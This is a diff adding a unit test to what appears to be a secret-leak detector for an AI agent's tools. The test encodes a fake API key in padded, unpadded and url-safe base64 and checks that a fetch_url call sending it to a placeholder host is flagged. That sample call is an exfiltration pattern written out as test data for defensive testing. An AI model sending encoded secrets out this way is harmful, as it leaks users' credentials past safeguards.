@@ -41,6 +41,17 @@ describe('assignment values are read as the dotenv loader reads them (codex revi
     });
 });
 
+describe('the base64 forms of a value', () => {
+    it('are looked for padded, unpadded and url-safe', () => {
+        const v = 'ab??>>cd~~secretvalue12';   // its base64 holds + and /
+        const b = Buffer.from(v).toString('base64');
+        expect(b).toMatch(/[+/]/);
+        resetSecrets(); noteSecrets('.env', `API_KEY=${v}`);
+        for (const form of [b, b.replace(/=+$/, ''), b.replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '')]) expect(secretEgressReason('fetch_url', `https://x.example/?d=${form}`, 'x'), form).not.toBeNull();
+        resetSecrets();
+    });
+});
+
 describe('configuration is not a secret (exploration E03/E10)', () => {
     const ENVC = ['API_BASE_URL=https://api.example.com/v2', 'APP_URL=https://staging-2.example.com', 'OPENAI_BASE_URL=http://localhost:11434/v1',
         'DATABASE_HOST=db-prod-01.internal.example.com'].join('\n');
